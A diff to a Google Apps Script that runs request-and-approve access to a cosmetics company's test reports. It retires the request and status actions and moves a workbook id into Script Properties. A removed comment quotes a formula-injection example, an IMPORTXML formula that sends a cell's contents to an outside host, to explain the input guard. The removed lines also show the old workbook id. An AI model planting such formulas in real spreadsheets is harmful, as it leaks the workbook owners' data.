@@ -1,3 +1,14 @@
+/* OWNER: ONE SCRIPT PROPERTY TO ADD BEFORE YOU REDEPLOY THIS VERSION (2026-12-20b)
+ *   The pack-shot workbook id used to be written in this file. It is now read from Script Properties.
+ *   1. script.google.com -> the vault access project -> Project Settings (gear) -> Script properties.
+ *   2. Add script property:  name THUMBS_BOOK_ID   value = the id of the pack-shot workbook
+ *      (the long text between /d/ and /edit in its address; pasting the whole address also works).
+ *   3. Deploy -> Manage deployments -> pencil -> Version: New version -> Deploy.
+ *   Until step 2 is done, reading the reports fails with "THUMBS_BOOK_ID is not set in Script Properties".
+ *   Check: open the Scripts page in the portal; the vault script should say version 2026-12-20b, and the
+ *   Test reports page should load with its pack shots.
+ */
+
 /* FACERINNA vault access — request, approve in the sheet, read the reports.
  *
  * WHAT IT IS FOR
@@ -66,10 +77,11 @@
  *
  *   Approving a row in the request list therefore no longer lets anybody in
  *   by itself. It mails the person to say: sign in to the portal with this
- *   address, and an admin will switch the reports on for you. The notice to
- *   you says the same. The actions the old page used (`request`, `code`,
- *   `redeem`, `check`, and `data` with a token minted that way) still answer,
- *   so nothing that calls them breaks, but no published page calls them.
+ *   address, and an admin will switch the reports on for you. The actions the
+ *   old page used (`code`, `redeem`, and `data` with a token minted that way)
+ *   still answer, but no published page calls them. `request` and `status`
+ *   were removed on 20 Dec 2026: the fx-vault-access function takes requests
+ *   now (see docs/script-retirement.md).
  *
  * HOW IT WORKED BEFORE (24 Sept to 18 Dec 2026)
  *   Approving a row mails them to say so -- no link in it. On the vault page
@@ -109,7 +121,7 @@ function sheetId_() {
 var SHEET_ID = sheetId_();   /* [REDACTED]; set ADMIN_WORKBOOK_ID in Script Properties */
 var REQ_TAB  = 'Vault requests';
 /* Changed whenever this file changes, so the portal's Scripts page can tell a script left on an older version. */
-var SCRIPT_VERSION = '2026-12-19';
+var SCRIPT_VERSION = '2026-12-20b';
 
 /* Where the reports are read: inside the portal, behind its sign-in. The approval mail sends people here.
    VAULT_URL is the old name for the same thing, kept so nothing that reads it breaks. */
@@ -132,8 +144,16 @@ var VAULT_URL = PORTAL_REPORTS_URL;
 var REPORTS_TITLE = 'FACERINNA Vault Reports';
 var REPORT_TABS = { reports: 'Reports', series: 'Series', skus: 'SKUs' };
 
-/* The pack-shot book is unchanged and still addressed by id and tab gid. */
-var THUMBS_BOOK  = '1F1zDeTnSrfZ7j7bIu7FfiHRW0eoXu3_n4NjFAmnWBfE';
+/* The pack-shot book is addressed by id and tab gid. The id is not written in this public file: it lives in
+   Script Properties under THUMBS_BOOK_ID (Project Settings -> Script properties). Read when the pack shots
+   are read, so the error below names the property that is missing. */
+function thumbsBookId_() {
+  var id = PropertiesService.getScriptProperties().getProperty('THUMBS_BOOK_ID');
+  if (!id) throw new Error('THUMBS_BOOK_ID is not set in Script Properties (Project Settings -> Script properties). It is the id of the pack-shot workbook.');
+  /* the whole address pasted in place of the id is the commonest slip: take the id out of it */
+  var m = String(id).match(/\/d\/([A-Za-z0-9_-]{20,})/);
+  return m ? m[1] : String(id).trim();
+}
 var GIDS = { thumbs: 524451717 };
 
 /* A signed-in device stays signed in until the row says otherwise -- a
@@ -145,18 +165,6 @@ var CODE_MINS  = 10;     /* a code is worth nothing after this long */
 var CODE_TRIES = 5;      /* wrong guesses before that code is dead */
 var CODE_GAP_MS = 60000; /* one code a minute per address */
 var FROM_NAME  = 'FACERINNA Regulatory Affairs';
-
-/* Who is told when somebody asks. Nobody watches a spreadsheet at a booth, so
-   without this a request can sit unseen all day. Leave it empty and the mail
-   goes to whoever owns the script; set an address to send it elsewhere, or set
-   it to '-' to switch the notice off entirely. */
-var NOTIFY_TO = '';
-
-/* The web app's own /exec address, used to build the Approve and Decline
-   buttons in that notice. Left empty it is asked for at run time, which is
-   right in every normal case; set it by hand only if the buttons ever come
-   out pointing at /dev instead of /exec. */
-var SELF_URL = '';
 
 var REQ_HEADERS = ['asked', 'name', 'email', 'organisation', 'status',
                    'token', 'expires', 'link sent', 'note', 'key'];
@@ -208,128 +216,14 @@ function json_(o) {
     .setMimeType(ContentService.MimeType.JSON);
 }
 
-/* --------------------------------------------------------------- requests */
+/* --------------------------------------------------------------- requests
 
-/* Body: {action:'request', name, email, organisation, consent:true}
- * Back: {ok:true, already:false}
- *
- * An address that has already asked does not get a second row. Otherwise a
- * visitor tapping the button twice leaves you two rows to decide about, and
- * approving one while the other says pending is a state nobody can read.
- */
-/* A spreadsheet cell that starts with = + - or @ is a FORMULA the moment the
-   workbook is opened, not text. These rows carry what a stranger typed into a
-   public form, so a "name" of =IMPORTXML("https://theirs/"&B2,"//a") would run
-   in our workbook, with our access, and hand them the row next to it. A
-   leading apostrophe makes Sheets keep the value as text; it does not show in
-   the cell and it does not change what anybody reads. */
-function cell_(v) {
-  var s = String(v == null ? '' : v);
-  return /^[=+\-@\t\r]/.test(s) ? "'" + s : s;
-}
-
-function requestAccess_(b) {
-  var name  = String(b.name || '').trim().replace(/\s+/g, ' ').slice(0, 80);
-  var email = String(b.email || '').trim().toLowerCase().slice(0, 120);
-  var org   = String(b.organisation || '').trim().replace(/\s+/g, ' ').slice(0, 120);
-
-  if (!name) return json_({ ok: false, error: 'Please give your name.' });
-  /* Starts with a letter or a digit, so it can never be a spreadsheet
-     formula. An address is looked up by its exact value, so it is the one
-     field that cannot be made safe with a leading apostrophe. */
-  if (!/^[A-Za-z0-9][^@\s]*@[^@\s]+\.[^@\s]+$/.test(email))
-    return json_({ ok: false, error: 'That does not look like an email address.' });
-  if (b.consent !== true)
-    return json_({ ok: false, error: 'Please agree to the note about your details.' });
-
-  /* The decision key. It is what makes the Approve and Decline buttons in the
-     notice safe to press: unguessable, one per request, and it never leaves
-     your mailbox. Without it those buttons would be a URL anyone could type. */
-  var key = Utilities.getUuid();
-
-  var lock = LockService.getScriptLock();
-  lock.waitLock(20000);
-  try {
-    var sh = reqTab_();
-    var found = findRow_(sh, email);
-    if (found) return json_({ ok: true, already: true, status: found.status });
-    sh.appendRow([new Date(), cell_(name), email, cell_(org), 'pending', '', '', '', '', key]);
-  } finally {
-    lock.releaseLock();
-  }
-
-  /* After the row is safely written, and never in a way that can undo it: a
-     mail server having a bad minute must not turn a visitor's accepted
-     request into an error on their screen. The row is the record; the notice
-     is a convenience. */
-  notifyNewRequest_(name, email, org, key);
-
-  return json_({ ok: true, already: false });
-}
-
-/* Tells you a request has come in, so you do not have to keep the workbook
-   open, and lets you decide from the mail itself. Silent on failure by
-   design -- see the call site. */
-function notifyNewRequest_(name, email, org, key) {
-  try {
-    if (NOTIFY_TO === '-') return;
-    var to = NOTIFY_TO || Session.getEffectiveUser().getEmail();
-    if (!to) return;
-    MailApp.sendEmail({
-      to: to,
-      name: FROM_NAME,
-      subject: 'Vault access requested: ' + name,
-      htmlBody: noticeBody_(name, email, org, key)
-    });
-  } catch (e) {
-    Logger.log('notify failed: ' + (e && e.message || e));
-  }
-}
-
-function noticeBody_(name, email, org, key) {
-  var body =
-    '<p><b>' + esc_(name) + '</b> asked to read the FACERINNA test reports.</p>' +
-    '<p>' + esc_(email) + (org ? '<br>' + esc_(org) : '') + '</p>';
-
-  /* No buttons rather than broken buttons: if the address cannot be worked
-     out, the mail still says who asked and where the list is. */
-  var self = selfUrl_();
-  if (self && key) {
-    body += '<p>' +
-      btn_(self + '?k=' + encodeURIComponent(key) + '&do=approve', 'Approve', '#1a7f37') +
-      '&nbsp;&nbsp;' +
-      btn_(self + '?k=' + encodeURIComponent(key) + '&do=decline', 'Decline', '#8a1c1c') +
-      '</p>' +
-      '<p style="color:#667;font-size:13px">Each button opens a page that asks ' +
-      'you to confirm. Nothing changes until you press the button on that page, ' +
-      'so a mail scanner following these links decides nothing.</p>';
-  }
-
-  body += '<p><b>Approving here does not open the reports by itself.</b> They are ' +
-          'read inside the portal now. After you approve, the person is mailed to ' +
-          'sign in to the portal; then, in the portal under <b>Members</b>, tick ' +
-          '<b>May open Test reports and claims</b> on their account.</p>' +
-          '<p style="color:#667;font-size:13px">You can also set the row\'s ' +
-          '<b>status</b> to <b>approved</b> by hand in the "' + esc_(REQ_TAB) +
-          '" tab. Either way they are mailed on their own.</p>' +
-          '<p><a href="https://docs.google.com/spreadsheets/d/' + SHEET_ID + '/edit">' +
-          'Open the request list</a></p>';
-  return body;
-}
-
-function btn_(href, label, colour) {
-  return '<a href="' + href + '" style="display:inline-block;padding:11px 22px;' +
-         'background:' + colour + ';color:#fff;text-decoration:none;border-radius:6px;' +
-         'font-weight:600;font-family:system-ui,sans-serif">' + label + '</a>';
-}
-
-/* Asked for at run time rather than stored, so a redeployment cannot leave a
-   stale address baked into every future mail. */
-function selfUrl_() {
-  if (SELF_URL) return SELF_URL;
-  try { return ScriptApp.getService().getUrl() || ''; }
-  catch (e) { return ''; }
-}
+   Requests to read the reports are no longer taken here. The `request` and `status` actions, the notice to
+   you with its Approve and Decline buttons, and the formula guard for what a stranger types, were removed on
+   20 Dec 2026: the fx-vault-access function (app/supabase/functions/fx-vault-access) files requests in the
+   database and an admin decides them in the portal, under Members > Access requests. No page calls either
+   action. What is left here works on the rows already in the "Vault requests" tab: approving one (the cell,
+   the edit trigger, or a notice already in your mailbox), the mail that follows, and `code` / `redeem`. */
 
 function findRow_(sh, email) {
   var last = sh.getLastRow();
@@ -967,29 +861,14 @@ function mmcCheck_(b) {
   return json_({ ok: true, result: 'not_found', reg_no: no, source: source });
 }
 
-/* Where a visitor checks on a request that has not been decided yet, without
-   needing a token they do not have. Says only whether it is pending, which is
-   what they asked and nothing more. */
-function checkStatus_(b) {
-  var email = String(b.email || '').trim().toLowerCase();
-  if (!email) return json_({ ok: false, reason: 'unknown' });
-  var found = findRow_(reqTab_(), email);
-  if (!found) return json_({ ok: true, status: 'none' });
-  if (found.status === 'approved')
-    return json_({ ok: true, status: found.token ? 'approved' : 'approving' });
-  return json_({ ok: true, status: found.status === 'pending' ? 'pending' : 'refused' });
-}
-
 /* ------------------------------------------------------- the one-time code
 
    Body: {action:'code', email}
    Back: {ok:true, status:'sent'|'pending'|'refused'|'none'}
 
    It answers with the row's real state rather than a blanket "if that address
-   is approved we have sent something". The `status` action above already
-   tells anyone the state of any address, so hiding it here would buy nothing
-   and would leave a visitor whose request is still pending waiting on a mail
-   that is never coming.                                                     */
+   is approved we have sent something": a visitor whose request is still
+   pending would otherwise wait on a mail that is never coming.              */
 function codeRequest_(b) {
   var email = String(b.email || '').trim().toLowerCase().slice(0, 120);
   if (!/^[A-Za-z0-9][^@\s]*@[^@\s]+\.[^@\s]+$/.test(email))
@@ -1236,7 +1115,7 @@ function readVault_() {
    Claims URL, pointing at internal Drive and Canva documents; those are not
    read here and must never be. */
 function readThumbs_() {
-  var rows = grid_(THUMBS_BOOK, GIDS.thumbs);
+  var rows = grid_(thumbsBookId_(), GIDS.thumbs);
   var hi = -1;
   for (var i = 0; i < rows.length; i++) {
     for (var j = 0; j < rows[i].length; j++) {
@@ -1272,9 +1151,7 @@ function doPost(e) {
     catch (bad) { return json_({ ok: false, error: 'bad json' }); }
 
     switch (String(b.action || '')) {
-      case 'request': return requestAccess_(b);
       case 'data':    return vaultData_(b);
-      case 'status':  return checkStatus_(b);
       case 'code':    return codeRequest_(b);
       case 'redeem':  return codeRedeem_(b);
       case 'portal':  return portalOpen_(b);
